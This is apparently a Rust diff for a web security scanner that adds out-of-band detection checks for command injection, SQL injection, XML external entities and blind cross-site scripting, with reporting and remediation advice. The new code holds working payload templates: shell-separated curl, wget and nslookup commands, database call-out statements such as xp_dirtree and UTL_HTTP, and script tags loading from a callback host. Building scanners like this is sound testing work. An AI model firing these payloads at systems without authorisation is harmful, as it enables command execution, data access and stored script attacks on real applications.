@@ -13,6 +13,77 @@ use bosun_oast::{Hit, Oast, Protocol};
 use crate::{Confidence, Finding, Point, Req, Severity, Shared, Strength};
 
 pub const SSRF_OAST: &str = "active-ssrf-oast";
+pub const CMDI_OAST: &str = "active-cmdi-oast";
+pub const SQLI_OAST: &str = "active-sqli-oast";
+pub const XXE_OAST: &str = "active-xxe-oast";
+/// Stores markup that loads a script from the OAST server when a reviewer's browser renders it: it saves data in
+/// the application, so it is off unless named.
+pub const XSS_BLIND: &str = "active-xss-blind";
+
+/// The checks that need an OAST session.
+pub const OAST_CHECKS: &[&str] = &[SSRF_OAST, CMDI_OAST, SQLI_OAST, XXE_OAST, XSS_BLIND];
+
+pub fn is_oast_check(id: &str) -> bool {
+    OAST_CHECKS.contains(&id)
+}
+
+/// How a callback to each check's probe is reported.
+struct Kind {
+    title: &'static str,
+    title_dns: &'static str,
+    severity: Severity,
+    /// What an HTTP callback proves; a name lookup alone is always firm.
+    http_confidence: Confidence,
+    remediation: &'static str,
+    cwe: u32,
+}
+
+fn kind(check: &str) -> Kind {
+    match check {
+        CMDI_OAST => Kind {
+            title: "OS command injection (out-of-band)",
+            title_dns: "OS command injection, name lookup only (out-of-band)",
+            severity: Severity::High,
+            http_confidence: Confidence::Certain,
+            remediation: "Never build shell commands from request data; call the program directly with an argument list and validate the value.",
+            cwe: 78,
+        },
+        SQLI_OAST => Kind {
+            title: "SQL injection (out-of-band)",
+            title_dns: "SQL injection, name lookup only (out-of-band)",
+            severity: Severity::High,
+            http_confidence: Confidence::Certain,
+            remediation: "Use parameterised queries, and take the database account's network and file access away.",
+            cwe: 89,
+        },
+        XXE_OAST => Kind {
+            title: "XML external entity injection (out-of-band)",
+            title_dns: "XML external entity injection, name lookup only (out-of-band)",
+            severity: Severity::High,
+            http_confidence: Confidence::Certain,
+            remediation: "Turn off DTDs, external entities and XInclude in the XML parser.",
+            cwe: 611,
+        },
+        XSS_BLIND => Kind {
+            title: "Blind cross-site scripting (out-of-band)",
+            title_dns: "Blind cross-site scripting, name lookup only (out-of-band)",
+            severity: Severity::High,
+            // Something rendered the stored markup and loaded the script, but a mail preview or a crawler can
+            // fetch a `src` without running it.
+            http_confidence: Confidence::Firm,
+            remediation: "Escape stored data where it is shown, in every view that shows it, including admin and support tools; send a Content-Security-Policy.",
+            cwe: 79,
+        },
+        _ => Kind {
+            title: "Server-side request forgery (out-of-band)",
+            title_dns: "Server-side name lookup of an injected host (out-of-band)",
+            severity: Severity::High,
+            http_confidence: Confidence::Certain,
+            remediation: "Do not fetch URLs taken from requests; if you must, resolve the name yourself, refuse internal addresses, and allow only listed hosts.",
+            cwe: 918,
+        },
+    }
+}
 
 /// The OAST session a scan uses and how long it waits for callbacks once the probes are sent.
 #[derive(Clone)]
@@ -57,25 +128,128 @@ pub(crate) async fn ssrf(sh: &Shared, req: &Req, point: &Point) {
     if sh.opts.strength == Strength::Low && !urlish(name) && !value.starts_with("http") {
         return;
     }
-    let tag = sh.marker();
-    let probe = o.client.payload(&tag);
+    let probe = o.client.payload(&sh.marker());
     let payload = probe.http_url();
-    let Some(a) = sh.send(req, req.bytes(Some((point, &payload)))).await else {
+    let raw = req.bytes(Some((point, &payload)));
+    fire(sh, req, SSRF_OAST, probe.tag, label, payload, raw).await;
+}
+
+/// Send one probe and remember which tag went where.
+async fn fire(
+    sh: &Shared,
+    req: &Req,
+    check: &'static str,
+    tag: String,
+    point: String,
+    payload: String,
+    raw: Vec<u8>,
+) {
+    let Some(a) = sh.send(req, raw).await else {
         return;
     };
     sh.pending
         .lock()
         .unwrap_or_else(std::sync::PoisonError::into_inner)
         .insert(
-            probe.tag,
+            tag,
             Pending {
-                check: SSRF_OAST,
+                check,
                 url: req.base_url(),
-                point: label,
+                point,
                 payload,
                 flow_id: a.flow_id,
             },
         );
+}
+
+/// Commands that make the host call out, in the forms a shell, a pipeline or a substitution would run.
+pub(crate) async fn cmdi(sh: &Shared, req: &Req, point: &Point) {
+    let Some(o) = &sh.opts.oast else { return };
+    let orig = req.value(point);
+    let mut shapes: Vec<&str> = vec![";curl http://{H}/;", "$(curl http://{H}/)"];
+    if sh.opts.strength != Strength::Low {
+        shapes.extend([
+            "|curl http://{H}/",
+            "`curl http://{H}/`",
+            "&&curl http://{H}/",
+            ";nslookup {H};",
+        ]);
+    }
+    if sh.opts.strength == Strength::High {
+        shapes.extend(["&nslookup {H}&", "|wget -q -O- http://{H}/"]);
+    }
+    for shape in shapes {
+        let probe = o.client.payload(&sh.marker());
+        let payload = format!("{orig}{}", shape.replace("{H}", &probe.host));
+        let raw = req.bytes(Some((point, &payload)));
+        fire(sh, req, CMDI_OAST, probe.tag, req.label(point), payload, raw).await;
+    }
+}
+
+/// Statements that make the database call out: a share lookup, an HTTP request or a connection to a host.
+pub(crate) async fn sqli(sh: &Shared, req: &Req, point: &Point) {
+    let Some(o) = &sh.opts.oast else { return };
+    let orig = req.value(point);
+    let mut shapes: Vec<&str> = vec![
+        "';exec master..xp_dirtree '//{H}/a'--",
+        "'||(select UTL_HTTP.REQUEST('http://{H}/') from dual)||'",
+    ];
+    if sh.opts.strength != Strength::Low {
+        shapes.extend([
+            "' and load_file('\\\\{H}\\a')-- -",
+            "';select dblink_connect('host={H} user=a dbname=a')--",
+            ";exec master..xp_dirtree '//{H}/a'--",
+        ]);
+    }
+    for shape in shapes {
+        let probe = o.client.payload(&sh.marker());
+        let payload = format!("{orig}{}", shape.replace("{H}", &probe.host));
+        let raw = req.bytes(Some((point, &payload)));
+        fire(sh, req, SQLI_OAST, probe.tag, req.label(point), payload, raw).await;
+    }
+}
+
+/// Markup that loads a script from the OAST host once something renders it; the application may show it to
+/// somebody else long after the answer.
+pub(crate) async fn blind_xss(sh: &Shared, req: &Req, point: &Point) {
+    let Some(o) = &sh.opts.oast else { return };
+    let mut shapes: Vec<&str> = vec!["\"><script src=//{H}/x.js></script>"];
+    if sh.opts.strength != Strength::Low {
+        shapes.extend([
+            "'><script src=//{H}/x.js></script>",
+            "<script src=//{H}/x.js></script>",
+        ]);
+    }
+    for shape in shapes {
+        let probe = o.client.payload(&sh.marker());
+        let payload = shape.replace("{H}", &probe.host);
+        let raw = req.bytes(Some((point, &payload)));
+        fire(sh, req, XSS_BLIND, probe.tag, req.label(point), payload, raw).await;
+    }
+}
+
+/// An XML body with an external entity (and, above low strength, a parameter entity) that points at the OAST host.
+pub(crate) async fn xxe(sh: &Shared, req: &Req) {
+    let Some(o) = &sh.opts.oast else { return };
+    let ct = req.content_type();
+    if !ct.to_ascii_lowercase().contains("xml") {
+        return;
+    }
+    let Some(body) = req.body_text() else { return };
+    type Build = fn(&str, &str) -> Option<String>;
+    let mut shapes: Vec<(&str, Build)> = vec![("xxe:oast-entity", crate::extra::with_entity)];
+    if sh.opts.strength != Strength::Low {
+        shapes.push(("xxe:oast-parameter-entity", crate::extra::with_parameter_entity));
+    }
+    for (point, build) in shapes {
+        let probe = o.client.payload(&sh.marker());
+        let Some(doc) = build(&body, &probe.http_url()) else {
+            return;
+        };
+        let r = req.with_body(req.method(), &ct, &doc);
+        let raw = r.bytes(None);
+        fire(sh, &r, XXE_OAST, probe.tag, point.into(), doc, raw).await;
+    }
 }
 
 /// Poll for callbacks until every probe has had an HTTP callback, the wait is over or the scan is stopped; report
@@ -140,21 +314,14 @@ pub(crate) async fn collect(sh: &Shared) -> Option<String> {
             continue;
         };
         let http = h.protocol == Protocol::Http;
+        let k = kind(p.check);
         sh.report(Finding {
             check: p.check.into(),
-            title: if http {
-                "Server-side request forgery (out-of-band)".into()
-            } else {
-                "Server-side name lookup of an injected host (out-of-band)".into()
-            },
-            severity: if http { Severity::High } else { Severity::Medium },
-            // A request from the application proves the fetch; a bare name lookup may come from a resolver
-            // or a filter on the way, so it is a firm finding at most.
-            confidence: if http {
-                Confidence::Certain
-            } else {
-                Confidence::Firm
-            },
+            title: if http { k.title } else { k.title_dns }.into(),
+            severity: if http { k.severity } else { Severity::Medium },
+            // A request proves the call; a bare name lookup may come from a resolver or a filter on the way,
+            // so it is a firm finding at most.
+            confidence: if http { k.http_confidence } else { Confidence::Firm },
             url: p.url.clone(),
             point: p.point.clone(),
             payload: p.payload.clone(),
@@ -166,11 +333,8 @@ pub(crate) async fn collect(sh: &Shared) -> Option<String> {
                 h.remote,
                 h.summary
             ),
-            remediation:
-                "Do not fetch URLs taken from requests; if you must, resolve the name yourself, refuse \
-                          internal addresses, and allow only listed hosts."
-                    .into(),
-            cwe: vec![918],
+            remediation: k.remediation.into(),
+            cwe: vec![k.cwe],
             flow_id: p.flow_id,
         });
     }
